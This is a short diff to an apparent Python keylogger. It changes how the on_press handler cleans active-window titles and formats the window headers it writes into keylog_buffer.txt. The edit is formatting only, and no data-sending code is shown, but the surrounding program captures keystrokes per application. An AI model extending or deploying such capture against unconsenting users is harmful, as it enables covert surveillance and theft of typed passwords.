@@ -850,10 +850,20 @@ def on_press(key):
             
         # Add active window title header when user switches windows
         header_text = ""
-        display_title = title if title else (proc_name[:-4] if proc_name.lower().endswith(".exe") else proc_name)
+        clean_title = title.strip()
+        # If title contains 'AppName.exe | WindowTitle' or 'AppName | WindowTitle', extract only the WindowTitle
+        if " | " in clean_title:
+            parts = clean_title.split(" | ", 1)
+            if parts[0].lower().endswith(".exe") or (proc_name and parts[0].lower() == proc_name.lower().replace(".exe", "")):
+                clean_title = parts[1].strip()
+        elif " - " in clean_title and clean_title.lower().startswith(proc_name.lower().replace(".exe", "") + " - "):
+            clean_title = clean_title[len(proc_name.replace(".exe", "")) + 3:].strip()
+
+        display_title = clean_title if clean_title else (proc_name[:-4] if proc_name.lower().endswith(".exe") else proc_name)
         if display_title and display_title != last_window_info:
             last_window_info = display_title
-            header_text = f"\n\n[ {display_title} ]\n"
+            header_text = f"\n\n[{display_title}]\n"
+
 
         buffer_path = os.path.join(STORAGE, "keylog_buffer.txt")
         with open(buffer_path, "a", encoding="utf-8") as f:
